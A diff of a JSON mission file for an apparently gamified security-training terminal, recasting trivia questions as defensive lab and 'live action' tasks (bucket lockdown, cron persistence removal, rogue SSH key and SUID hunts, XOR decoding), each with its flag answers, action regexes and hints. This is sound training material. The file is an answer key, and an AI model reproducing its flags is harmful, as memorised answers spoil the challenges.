+      "prompt": "[⚡ LIVE ACTION] Probe \"curl http://10.10.30.33/s3-bucket-acl\" — the archive bucket allows AllUsers READ! Seal public bucket access LIVE via \"patch s3 block-public\"!",
       "answers": [
-        "acl",
-        "s3 acl",
-        "bucket acl"
+        "fs{s3_acl_public_33}",
+        "fs{patch_s3_block}"
       ],
-      "hint": "Short for Access Control List.",
-      "toolHint": "status",
-      "lesson": "Enable Account-Level Block Public Access and disable legacy S3 ACLs in favor of strict least-privilege IAM policies."
+      "actionPatterns": [
+        "^patch\\s+s3\\s+block-public$"
+      ],
+      "actionExample": "patch s3 block-public",
+      "hint": "Step 1: curl http://10.10.30.33/s3-bucket-acl  |  Step 2: patch s3 block-public",
+      "toolHint": "patch",
+      "lesson": "Account-level Block Public Access + least-privilege IAM policies prevent cloud bucket leaks."
     },
     {
       "num": 45,
@@ -964,17 +2512,20 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
-      "domain": "Cloud & IAM",
-      "title": "Least Privilege Principle Acronym",
-      "prompt": "What 4-letter security model replaces implicit LAN trust with \"never trust, always verify\" per-request identity and device checks? (Two words: Zero _____ — submit both words or ZTNA).",
+      "category": "Forensics",
+      "domain": "Forensics & SSH",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Solid Logic",
+      "title": "Live Rogue SSH Authorized Key Hunt",
+      "prompt": "[FORENSICS LAB] Inspect \"/home/analyst/.ssh/authorized_keys\" using \"cat ~/.ssh/authorized_keys\" — an attacker planted a backdoor key! Submit the FS{...} flag tagged on that rogue key.",
       "answers": [
-        "zero trust",
-        "ztna",
-        "zero-trust"
+        "fs{rogue_ssh_key_77}"
       ],
-      "hint": "Zero _____ architecture.",
-      "toolHint": "status",
-      "lesson": "Zero Trust assumes the network perimeter can be breached and authenticates every workload and session explicitly."
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: cat ~/.ssh/authorized_keys",
+      "toolHint": "cat",
+      "lesson": "Always audit ~/.ssh/authorized_keys during incident response because attackers plant stealth SSH keys for persistence."
     },
     {
       "num": 46,
@@ -983,16 +2534,22 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
-      "domain": "Linux & Kernel",
-      "title": "Linux Kernel MAC Framework",
-      "prompt": "Debian and Ubuntu enforce per-binary confinement profiles (stored in /etc/apparmor.d/) that stop compromised services from reading arbitrary files. Name this framework.",
+      "category": "Misc",
+      "domain": "Linux Hardening",
+      "missionType": "live-action",
+      "difficultyFeel": "Tactical",
+      "title": "Live AppArmor Profile Enforcement",
+      "prompt": "[⚡ LIVE ACTION] Harden workstation-01 service confinement profiles LIVE by executing \"patch apparmor enforce\" to lock Nginx and worker binaries inside Mandatory Access Control!",
       "answers": [
-        "apparmor",
-        "selinux"
+        "fs{patch_apparmor_enforce}"
       ],
-      "hint": "Starts with App... (preinstalled on Debian/Ubuntu/CyberDeckOS).",
-      "toolHint": "status",
-      "lesson": "Running aa-enforce /etc/apparmor.d/* confines browsers, web servers, and parsers even if a zero-day occurs."
+      "actionPatterns": [
+        "^patch\\s+apparmor\\s+enforce$"
+      ],
+      "actionExample": "patch apparmor enforce",
+      "hint": "Execute live command: patch apparmor enforce",
+      "toolHint": "patch",
+      "lesson": "Enforcing AppArmor profiles confines web servers and parsers even if an application bug is triggered."
     },
     {
       "num": 47,
@@ -1001,16 +2558,22 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
-      "domain": "Linux & Kernel",
-      "title": "Inspect Open Listening Sockets",
-      "prompt": "On modern Linux systems (replacing legacy netstat), which 2-letter iproute2 command lists listening TCP/UDP sockets with owning process IDs (e.g., \"<cmd> -tulnp\")?",
+      "category": "Forensics",
+      "domain": "Forensics & Sockets",
+      "missionType": "live-action",
+      "difficultyFeel": "Solid Logic",
+      "title": "Live Rogue Node Debug Port Termination",
+      "prompt": "[⚡ LIVE ACTION] Run \"ss -tulnp\" — an exposed Node.js debug inspector is listening publicly on 0.0.0.0:9229! Find its PID via \"ps aux\" / \"ss -tulnp\" and terminate it LIVE via \"kill -9 <pid>\"!",
       "answers": [
-        "ss",
-        "ss -tulnp"
+        "fs{killed_node_6044}"
       ],
-      "hint": "Two identical letters standing for Socket Statistics.",
-      "toolHint": "status",
-      "lesson": "Regularly running \"ss -tulnp\" immediately exposes unauthorized reverse listeners or rogue local services."
+      "actionPatterns": [
+        "^kill\\s+(-9\\s+)?6044$"
+      ],
+      "actionExample": "kill -9 6044",
+      "hint": "Step 1: ss -tulnp (spot 0.0.0.0:9229 PID 6044)  |  Step 2: kill -9 6044",
+      "toolHint": "kill",
+      "lesson": "Exposing V8 inspector port 9229 on 0.0.0.0 grants unauthenticated arbitrary code execution — bind debuggers strictly to loopback."
     },
     {
       "num": 48,
@@ -1019,15 +2582,20 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
+      "category": "Crypto",
       "domain": "SOC & Crypto",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Tactical",
       "title": "Single-Byte XOR Keystream (0x2A)",
-      "prompt": "Memory dump yielded XOR-obfuscated string (key 0x2A): \"69 73 68 6f 78 6e 6f 69 61\". Decrypt with built-in \"xor\".",
+      "prompt": "[CRYPTO LAB] Memory dump yielded XOR-obfuscated string (key 0x2A): \"6c 79 51 69 73 68 6f 78 6e 6f 69 61 75 1e 12 57\". Decrypt with built-in \"xor 0x2A <hex>\".",
       "answers": [
-        "cyberdeck"
+        "fs{cyberdeck_48}"
       ],
+      "actionPatterns": [],
+      "actionExample": "",
       "hint": "Run: xor 0x2A <hex bytes>",
       "toolHint": "xor",
-      "lesson": "Single-byte XOR is heavily used in malware config blocks; frequency analysis or known-plaintext cribbing cracks it in milliseconds."
+      "lesson": "Single-byte XOR is heavily used in malware config blocks and decrypts instantly offline."
     },
     {
       "num": 49,
@@ -1036,15 +2604,20 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
+      "category": "Crypto",
       "domain": "SOC & Crypto",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Solid Logic",
       "title": "Reversed Caesar +7 Recovery",
-      "prompt": "Triage log contains reversed Caesar +7 payload: \"KYHBNAVVY\". Reverse first, then shift -7.",
+      "prompt": "[CRYPTO LAB] Triage log contains reversed Caesar +7 payload: \"}94_KYHBNAVVY{ZM\". Reverse first (\"rev\"), then shift -7 (\"caesar -7\")!",
       "answers": [
-        "rootguard"
+        "fs{rootguard_49}"
       ],
+      "actionPatterns": [],
+      "actionExample": "",
       "hint": "Chain: rev <text> -> caesar -7 <result>",
       "toolHint": "rev",
-      "lesson": "Chaining simple transformations is common in CTF and malware droppers — break them down one reversible layer at a time."
+      "lesson": "Unwrap chained transformations one deterministic step at a time in reverse order."
     },
     {
       "num": 50,
@@ -1053,16 +2626,21 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
-      "domain": "DFIR & Logs",
-      "title": "SHA-256 Chain of Custody Check",
-      "prompt": "Run built-in \"hash cyberdeck\" and submit the first 8 lowercase hexadecimal characters of the resulting SHA-256 digest.",
+      "category": "Crypto",
+      "domain": "DFIR & Crypto",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Tactical",
+      "title": "SHA-256 Chain-of-Custody Verification",
+      "prompt": "[CRYPTO LAB] Run built-in \"hash cyberdeck\" and submit the first 8 lowercase hexadecimal characters of the resulting SHA-256 digest!",
       "answers": [
         "e797a996",
         "e797a9960ae66084cc122a2cf48950f966ffbbdd3f03dc2b1b74e986c3c9a185"
       ],
+      "actionPatterns": [],
+      "actionExample": "",
       "hint": "Run: hash cyberdeck and copy the first 8 hex characters.",
       "toolHint": "hash",
-      "lesson": "Cryptographic SHA-256 hashes (starting with e797a996 for \"cyberdeck\") prove digital evidence was not altered during DFIR chain-of-custody."
+      "lesson": "SHA-256 hashes prove digital evidence was not altered during DFIR chain-of-custody."
     },
     {
       "num": 51,
@@ -1071,17 +2649,22 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
-      "domain": "Web & OWASP",
-      "title": "Subresource Integrity Attribute",
-      "prompt": "When loading a third-party stylesheet or script from a CDN, which 3-letter security mechanism (HTML attribute \"integrity=\") verifies the file hash before execution?",
+      "category": "Web",
+      "domain": "Web Hardening",
+      "missionType": "live-action",
+      "difficultyFeel": "Solid Logic",
+      "title": "Live Subresource Integrity (SRI) Patch",
+      "prompt": "[⚡ LIVE ACTION] Protect external CDN scripts from supply-chain tampering LIVE by executing \"patch sri enable\"!",
       "answers": [
-        "sri",
-        "subresource integrity",
-        "integrity"
+        "fs{patch_sri_enable}"
       ],
-      "hint": "Short for Subresource Integrity.",
-      "toolHint": "status",
-      "lesson": "SRI guarantees a compromised CDN cannot silently swap a trusted library for malicious JavaScript."
+      "actionPatterns": [
+        "^patch\\s+sri\\s+enable$"
+      ],
+      "actionExample": "patch sri enable",
+      "hint": "Execute live command: patch sri enable",
+      "toolHint": "patch",
+      "lesson": "Subresource Integrity (integrity=\"sha384-...\") ensures a compromised CDN cannot swap trusted JS/CSS files."
     },
     {
       "num": 52,
@@ -1090,17 +2673,22 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
-      "domain": "Network Forensics",
-      "title": "Encrypted DNS Over TLS Port",
-      "prompt": "While DNS-over-HTTPS (DoH) uses TCP/443, what dedicated TCP port is assigned by IANA for DNS-over-TLS (DoT)?",
+      "category": "Misc",
+      "domain": "Network Hardening",
+      "missionType": "live-action",
+      "difficultyFeel": "Tactical",
+      "title": "Live DNS-over-HTTPS Egress Enforcement",
+      "prompt": "[⚡ LIVE ACTION] Block unencrypted outbound UDP/53 leaks and enforce encrypted DNS-over-HTTPS/TLS LIVE via \"patch dns doh-block53\"!",
       "answers": [
-        "853",
-        "tcp/853",
-        "port 853"
+        "fs{patch_dns_doh}"
       ],
-      "hint": "Three-digit port in the 850s.",
-      "toolHint": "status",
-      "lesson": "Configuring systemd-resolved with DNSOverTLS=yes encrypts resolver lookups over TCP/853."
+      "actionPatterns": [
+        "^patch\\s+dns\\s+doh-block53$"
+      ],
+      "actionExample": "patch dns doh-block53",
+      "hint": "Execute live command: patch dns doh-block53",
+      "toolHint": "patch",
+      "lesson": "Blocking legacy UDP/53 egress forces endpoints to use encrypted DoH (443) or DoT (853)."
     },
     {
       "num": 53,
@@ -1109,15 +2697,20 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
-      "domain": "Linux & Kernel",
-      "title": "Systemd Journal Forensic Reader",
-      "prompt": "Which single Linux command queries structured systemd service, kernel, and authentication logs (e.g., \"<cmd> -u ssh -n 50\")?",
+      "category": "Forensics",
+      "domain": "DFIR & Logs",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Solid Logic",
+      "title": "Kernel auditd Syscall Execve Hunt",
+      "prompt": "[FORENSICS LAB] Inspect \"/var/log/audit/audit.log\" using \"cat /var/log/audit/audit.log\" — find the syscall=59 alert where www-data spawned bash and capture its FS{...} tag!",
       "answers": [
-        "journalctl"
+        "fs{audit_syscall_59}"
       ],
-      "hint": "Ends in ctl, reads the systemd journal.",
-      "toolHint": "status",
-      "lesson": "journalctl -p err -b surfaces high-priority boot errors and intrusion anomalies across all systemd units."
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: cat /var/log/audit/audit.log and read line 1.",
+      "toolHint": "cat",
+      "lesson": "Kernel auditd rules on execve catch web workers spawning unexpected interactive shells immediately."
     },
     {
       "num": 54,
@@ -1126,17 +2719,22 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
-      "domain": "Cloud & IAM",
-      "title": "TLS Certificate Transparency",
-      "prompt": "Which 4-letter protocol upgrades HTTP/2 & TLS handshakes to 1-RTT while removing weak CBC/RC4/SHA-1 ciphers permanently? (Format: TLS 1.X)",
+      "category": "Misc",
+      "domain": "Network Hardening",
+      "missionType": "live-action",
+      "difficultyFeel": "Tactical",
+      "title": "Live TLS 1.3 Strict Enforcement",
+      "prompt": "[⚡ LIVE ACTION] Earlier in \"pcap tls_c2.pcap\" we spotted a weak TLS 1.2 RC4 downgrade! Enforce TLS 1.3 strictly LIVE via \"patch tls version=1.3\"!",
       "answers": [
-        "tls 1.3",
-        "tls1.3",
-        "1.3"
+        "fs{patch_tls_13}"
       ],
-      "hint": "Latest major version of Transport Layer Security.",
-      "toolHint": "status",
-      "lesson": "Enforcing TLS 1.3 + Forward Secrecy (ECDHE) protects recorded traffic against future private-key compromise."
+      "actionPatterns": [
+        "^patch\\s+tls\\s+version=1\\.3$"
+      ],
+      "actionExample": "patch tls version=1.3",
+      "hint": "Execute live command: patch tls version=1.3",
+      "toolHint": "patch",
+      "lesson": "Enforcing TLS 1.3 with forward secrecy eliminates weak CBC/RC4/SHA-1 downgrade suites permanently."
     },
     {
       "num": 55,
@@ -1145,17 +2743,20 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
-      "domain": "DFIR & Logs",
-      "title": "DNS Tunneling Detection Signal",
-      "prompt": "Inspect \"cat dns_zone.txt\". What high-entropy subdomain pattern is used to exfiltrate stolen bytes covertly over DNS TXT/A queries? (Two words: DNS _____)",
+      "category": "Forensics",
+      "domain": "DFIR & DNS",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Solid Logic",
+      "title": "DNS Zone Covert Hex Label Hunt",
+      "prompt": "[FORENSICS LAB] Inspect \"/lab/evidence/dns_zone.txt\" (\"cat dns_zone.txt\"), extract the hex subdomain label before \".01.c2-sync.fs.local\", and decode it via \"hex2txt\"!",
       "answers": [
-        "dns tunneling",
-        "dns exfiltration",
-        "tunneling"
+        "fs{dns_covert_55}"
       ],
-      "hint": "Check \"cat dns_zone.txt\" — covert channel over DNS.",
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Chain: cat dns_zone.txt -> hex2txt <leftmost hex label>",
       "toolHint": "cat",
-      "lesson": "Monitoring abnormal DNS query length, Shannon entropy, and NXDOMAIN bursts catches DNS C2 tunnels quickly."
+      "lesson": "Monitoring abnormal DNS subdomain entropy and hex labels exposes covert DNS exfiltration rapidly."
     },
     {
       "num": 56,
@@ -1164,15 +2765,21 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
-      "domain": "Linux & Kernel",
-      "title": "Shadow Persistence SUID Audit",
-      "prompt": "Inspect \"cat crontab.bak\". Identify the 4-digit octal mode matching \"-rwsr-xr-x\" (verify via \"chmod 4755\") that allows a binary to run with owner root privileges.",
+      "category": "Forensics",
+      "domain": "Linux & Forensics",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Challenging",
+      "title": "Live Rogue SUID Binary Audit",
+      "prompt": "[FORENSICS LAB] Inspect \"/var/log/audit/audit.log\" or \"/lab/evidence/crontab.bak\" — identify the unexpected root SUID binary path (mode 4755) planted on the host!",
       "answers": [
-        "4755"
+        "/usr/local/bin/sys_diag",
+        "sys_diag"
       ],
-      "hint": "SUID adds 4000 to standard 755 -> test with \"chmod 4755\".",
-      "toolHint": "chmod",
-      "lesson": "Audit unexpected SUID binaries regularly using \"find / -perm -4000 -type f 2>/dev/null\"."
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: grep SUID /var/log/audit/audit.log  OR  cat crontab.bak",
+      "toolHint": "grep",
+      "lesson": "Auditing unexpected SUID binaries (\"find / -perm -4000\") catches local privilege escalation backdoors."
     },
     {
       "num": 57,
@@ -1181,15 +2788,22 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
-      "domain": "Linux & Kernel",
-      "title": "Sticky Bit Shared Directory Mode",
-      "prompt": "Why can non-root users create files in /tmp without deleting other users' files? Give the 4-digit octal mode for \"drwxrwxrwt\" (rwx for all + Sticky Bit).",
+      "category": "Forensics",
+      "domain": "Linux & Forensics",
+      "missionType": "live-action",
+      "difficultyFeel": "Hardcore",
+      "title": "Live Cron Persistence File Eradication",
+      "prompt": "[⚡ LIVE ACTION] Inspect \"/etc/cron.d/sys_health_sync\" via \"cat /etc/cron.d/sys_health_sync\" — a malicious persistence job respawns the reverse shell every 5 minutes! Delete it LIVE with \"rm /etc/cron.d/sys_health_sync\"!",
       "answers": [
-        "1777"
+        "fs{cron_persist_4444}"
       ],
-      "hint": "Sticky bit = 1000 + 777 -> test with \"chmod 1777\".",
-      "toolHint": "chmod",
-      "lesson": "Always verify /tmp and /var/tmp retain the 1777 sticky bit and mount with noexec,nosuid,nodev where possible."
+      "actionPatterns": [
+        "^rm\\s+(-[rf]+\\s+)?/etc/cron\\.d/sys_health_sync$"
+      ],
+      "actionExample": "rm /etc/cron.d/sys_health_sync",
+      "hint": "Step 1: cat /etc/cron.d/sys_health_sync  |  Step 2: rm /etc/cron.d/sys_health_sync",
+      "toolHint": "rm",
+      "lesson": "Deleting dropped malware without removing cron/systemd persistence guarantees automatic re-infection."
     },
     {
       "num": 58,
@@ -1198,16 +2812,20 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
-      "domain": "DFIR & Logs",
-      "title": "Disguised ELF Binary Magic Bytes",
-      "prompt": "File Carving -> An image named \"invoice.jpg\" actually starts with hex magic bytes \"7F 45 4C 46\". Name this 3-letter executable binary format.",
+      "category": "Forensics",
+      "domain": "DFIR & Binary",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Challenging",
+      "title": "Hidden ELF Beacon XOR Config Extraction",
+      "prompt": "[FORENSICS LAB] Inspect \"/tmp/.xmr_beacon\" via \"strings /tmp/.xmr_beacon\", note its ELF magic (7F 45 4C 46) and XOR key 0x55, then decrypt its payload_hex using \"xor 0x55 <hex>\"!",
       "answers": [
-        "elf",
-        "linux elf"
+        "fs{elf_beacon_0x55}"
       ],
-      "hint": "45 4C 46 in ASCII spells the 3-letter Linux binary format.",
-      "toolHint": "hex2txt",
-      "lesson": "Never trust file extensions! Always inspect magic bytes (\"file\" or \"xxd\") during malware upload validation."
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Chain: strings /tmp/.xmr_beacon -> xor 0x55 <payload_hex>",
+      "toolHint": "strings",
+      "lesson": "Extracting .rodata strings and decrypting XOR config blocks reveals malware C2 infrastructure offline."
     },
     {
       "num": 59,
@@ -1216,18 +2834,20 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
-      "domain": "DFIR & Logs",
-      "title": "Disguised Windows PE Magic Bytes",
-      "prompt": "Forensics -> An uploaded archive begins with hex \"4D 5A\" (\"MZ\") followed by a PE header. What 2-letter format identifies Windows executables/DLLs?",
+      "category": "Forensics",
+      "domain": "DFIR & Carving",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Hardcore",
+      "title": "Disguised Polyglot Upload Header Inspection",
+      "prompt": "[FORENSICS LAB] Inspect \"/var/www/uploads/invoice.jpg\" via \"cat /var/www/uploads/invoice.jpg\" — its magic bytes are 4D 5A (Windows PE/MZ), not JPEG! Submit the EMBEDDED_TAG flag!",
       "answers": [
-        "pe",
-        "mz",
-        "pe32",
-        "pe64"
+        "fs{magic_polyglot_mz}"
       ],
-      "hint": "Portable Executable (2 letters).",
-      "toolHint": "hex2txt",
-      "lesson": "Blocking unexpected MZ/PE and ELF magic bytes at upload gateways prevents polyglot payload staging."
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: cat /var/www/uploads/invoice.jpg",
+      "toolHint": "cat",
+      "lesson": "Always validate uploaded files by binary magic bytes rather than trusting client extensions."
     },
     {
       "num": 60,
@@ -1236,16 +2856,20 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
-      "domain": "DFIR & Logs",
-      "title": "ZIP / DOCX / JAR Archive Magic",
-      "prompt": "Carving -> A raw packet capture contains embedded bytes starting with \"50 4B 03 04\" (\"PK..\"). Name the 3-letter archive format.",
+      "category": "Forensics",
+      "domain": "DFIR & Carving",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Challenging",
+      "title": "Archive Traversal Header Inspection (report.docx)",
+      "prompt": "[FORENSICS LAB] Inspect \"/var/www/uploads/report.docx\" via \"cat /var/www/uploads/report.docx\" — catch the Zip Slip member inside the 50 4B 03 04 archive and submit its EMBEDDED_TAG!",
       "answers": [
-        "zip",
-        "pkzip"
+        "fs{pkzip_slip_504b}"
       ],
-      "hint": "Named after Phil Katz (PK) — 3-letter archive format.",
-      "toolHint": "hex2txt",
-      "lesson": "DOCX, XLSX, APK, and JAR files all use ZIP magic headers; inspect inner manifests before opening untrusted files."
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: cat /var/www/uploads/report.docx",
+      "toolHint": "cat",
+      "lesson": "Verify canonical realpath boundaries before extracting any ZIP/DOCX/JAR archive member."
     },
     {
       "num": 61,
@@ -1254,15 +2878,20 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
+      "category": "Forensics",
       "domain": "Malware & MITRE",
-      "title": "MITRE ATT&CK Ransomware Encryption",
-      "prompt": "Threat Intel -> A ransomware syndicate encrypts production Linux volumes for extortion. What MITRE ATT&CK Technique ID covers \"Data Encrypted for Impact\" (Txxxx)?",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Hardcore",
+      "title": "SOC Rulebook: Ransomware Encryption Mapping",
+      "prompt": "[FORENSICS LAB] Inspect \"/lab/evidence/yara_sigma_soc.txt\" via \"grep T1486 yara_sigma_soc.txt\" to retrieve the exact MITRE ATT&CK Ransomware Encryption mapping flag!",
       "answers": [
-        "t1486"
+        "fs{mitre_t1486_enc}"
       ],
-      "hint": "Impact tactic ID starting with T148..",
-      "toolHint": "status",
-      "lesson": "Mapping incidents to MITRE ATT&CK IDs (like T1486) lets SOC teams build reusable Sigma/EDR detection rules."
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: grep T1486 yara_sigma_soc.txt",
+      "toolHint": "grep",
+      "lesson": "Mapping incidents to MITRE ATT&CK IDs (T1486) aligns detection rules across SIEM and EDR teams."
     },
     {
       "num": 62,
@@ -1271,15 +2900,20 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
+      "category": "Forensics",
       "domain": "Malware & MITRE",
-      "title": "MITRE ATT&CK Phishing Initial Access",
-      "prompt": "Incident Report -> Employee clicked a spoofed invoice attachment leading to workstation compromise. What MITRE ATT&CK Technique ID covers Phishing (Txxxx)?",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Challenging",
+      "title": "SOC Rulebook: Phishing Initial Access Mapping",
+      "prompt": "[FORENSICS LAB] Query \"/lab/evidence/yara_sigma_soc.txt\" via \"grep T1566 yara_sigma_soc.txt\" and extract the T1566 Phishing mapping flag!",
       "answers": [
-        "t1566"
+        "fs{mitre_t1566_phish}"
       ],
-      "hint": "Initial Access technique ID in the T156x range.",
-      "toolHint": "status",
-      "lesson": "T1566 (Phishing) remains a top initial access vector — combine DMARC p=reject with FIDO2 hardware MFA."
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: grep T1566 yara_sigma_soc.txt",
+      "toolHint": "grep",
+      "lesson": "Combining DMARC p=reject + FIDO2 passkeys neutralizes T1566 phishing credential capture."
     },
     {
       "num": 63,
@@ -1288,15 +2922,20 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
+      "category": "Forensics",
       "domain": "Malware & MITRE",
-      "title": "MITRE ATT&CK OS Credential Dumping",
-      "prompt": "EDR Alert -> Suspicious process attempted to read LSASS memory / /etc/shadow hashes. What MITRE ATT&CK Technique ID covers OS Credential Dumping (Txxxx)?",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Hardcore",
+      "title": "SOC Rulebook: Credential Dumping Mapping",
+      "prompt": "[FORENSICS LAB] Query \"/lab/evidence/yara_sigma_soc.txt\" via \"grep T1003 yara_sigma_soc.txt\" and extract the T1003 OS Credential Dumping flag!",
       "answers": [
-        "t1003"
+        "fs{mitre_t1003_creds}"
       ],
-      "hint": "Credential Access ID starting with T100..",
-      "toolHint": "status",
-      "lesson": "Enable Credential Guard (Windows) and strict ptrace_scope=2 + shadow permissions (Linux) to block T1003."
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: grep T1003 yara_sigma_soc.txt",
+      "toolHint": "grep",
+      "lesson": "Strict ptrace_scope=2 + Credential Guard blocks memory/shadow credential harvesting."
     },
     {
       "num": 64,
@@ -1305,15 +2944,20 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
+      "category": "Forensics",
       "domain": "Malware & MITRE",
-      "title": "MITRE ATT&CK Process Injection",
-      "prompt": "Memory Forensics -> Malware allocated RWX memory inside a trusted svchost.exe process. What MITRE ATT&CK Technique ID covers Process Injection (Txxxx)?",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Challenging",
+      "title": "SOC Rulebook: Process Injection Mapping",
+      "prompt": "[FORENSICS LAB] Query \"/lab/evidence/yara_sigma_soc.txt\" via \"grep T1055 yara_sigma_soc.txt\" and extract the T1055 Process Injection flag!",
       "answers": [
-        "t1055"
+        "fs{mitre_t1055_inj}"
       ],
-      "hint": "Defense Evasion / Privilege Escalation ID T105x.",
-      "toolHint": "status",
-      "lesson": "Monitor unbacked executable memory regions (Volatility malfind) and anomalous cross-process OpenProcess calls."
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: grep T1055 yara_sigma_soc.txt",
+      "toolHint": "grep",
+      "lesson": "Monitoring unbacked RWX memory pages and cross-process ptrace/OpenProcess calls catches T1055."
     },
     {
       "num": 65,
@@ -1322,15 +2966,20 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
+      "category": "Forensics",
       "domain": "Malware & MITRE",
-      "title": "MITRE ATT&CK Command & Scripting",
-      "prompt": "SOC Alert -> Encoded PowerShell / Bash one-liner spawned directly from a web server worker. What MITRE ATT&CK Technique ID covers Command and Scripting Interpreter (Txxxx)?",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Hardcore",
+      "title": "SOC Rulebook: Scripting Interpreter Mapping",
+      "prompt": "[FORENSICS LAB] Query \"/lab/evidence/yara_sigma_soc.txt\" via \"grep T1059 yara_sigma_soc.txt\" and extract the T1059 Command & Scripting flag!",
       "answers": [
-        "t1059"
+        "fs{mitre_t1059_script}"
       ],
-      "hint": "Execution tactic ID in the T105x range.",
-      "toolHint": "status",
-      "lesson": "Web workers (www-data/nginx) should almost never spawn interactive shells; alert immediately on T1059 child processes."
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: grep T1059 yara_sigma_soc.txt",
+      "toolHint": "grep",
+      "lesson": "Alert immediately whenever web worker processes spawn bash/sh/PowerShell child interpreters."
     },
     {
       "num": 66,
@@ -1339,17 +2988,23 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
-      "domain": "Linux & Kernel",
-      "title": "Firewall Rule Shadowing Audit",
-      "prompt": "Inspect \"cat firewall.rules\". Rule #1 ALLOWS 0.0.0.0/0 to TCP/22 BEFORE Rule #2 DENIES 203.0.113.0/24. Because iptables evaluates top-down, which rule number shadows the deny?",
+      "category": "Misc",
+      "domain": "Linux Hardening",
+      "missionType": "live-action",
+      "difficultyFeel": "Challenging",
+      "title": "Live Shadowed Firewall Rule Reordering",
+      "prompt": "[⚡ LIVE ACTION] Inspect \"/etc/firewall/nftables.rules\" (\"cat /etc/firewall/nftables.rules\") — Rule 01 shadows Rule 02! Fix the top-down rule order LIVE using \"patch firewall reorder\"!",
       "answers": [
-        "1",
-        "rule 1",
-        "rule #1"
+        "fs{fw_shadow_rule01}",
+        "fs{patch_fw_reorder}"
       ],
-      "hint": "Check \"cat firewall.rules\" — first matching rule wins in iptables.",
-      "toolHint": "cat",
-      "lesson": "Always place specific DENY/DROP rules above broad ALLOW rules, or better yet use a default-DROP policy with narrow allowlists."
+      "actionPatterns": [
+        "^patch\\s+firewall\\s+reorder$"
+      ],
+      "actionExample": "patch firewall reorder",
+      "hint": "Step 1: cat /etc/firewall/nftables.rules  |  Step 2: patch firewall reorder",
+      "toolHint": "patch",
+      "lesson": "Top-down firewalls stop at the first match — always place specific DENY rules above broad ALLOW rules."
     },
     {
       "num": 67,
@@ -1358,16 +3013,22 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
-      "domain": "Linux & Kernel",
-      "title": "Kernel Ptrace Restriction Sysctl",
-      "prompt": "Which Linux sysctl parameter (kernel.yama._____) restricts non-root processes from attaching debuggers or dumping memory of sibling user processes?",
+      "category": "Misc",
+      "domain": "Linux Hardening",
+      "missionType": "live-action",
+      "difficultyFeel": "Hardcore",
+      "title": "Live Kernel Ptrace Scope Hardening",
+      "prompt": "[⚡ LIVE ACTION] Inspect \"/etc/sysctl.conf\" (\"cat /etc/sysctl.conf\") — ptrace_scope is 0, allowing sibling processes to dump SSH/browser RAM! Lock it LIVE via \"patch sysctl ptrace_scope=2\"!",
       "answers": [
-        "ptrace_scope",
-        "kernel.yama.ptrace_scope"
+        "fs{patch_sysctl_ptrace}"
       ],
-      "hint": "Starts with ptrace_... under kernel.yama.",
-      "toolHint": "status",
-      "lesson": "Setting kernel.yama.ptrace_scope = 2 prevents user-space malware from injecting into your running browser or SSH agent."
+      "actionPatterns": [
+        "^patch\\s+sysctl\\s+(kernel\\.yama\\.)?ptrace_scope=2$"
+      ],
+      "actionExample": "patch sysctl ptrace_scope=2",
+      "hint": "Step 1: cat /etc/sysctl.conf  |  Step 2: patch sysctl ptrace_scope=2",
+      "toolHint": "patch",
+      "lesson": "Setting kernel.yama.ptrace_scope=2 blocks non-root debugger attachment and memory injection."
     },
     {
       "num": 68,
@@ -1376,16 +3037,22 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
-      "domain": "Linux & Kernel",
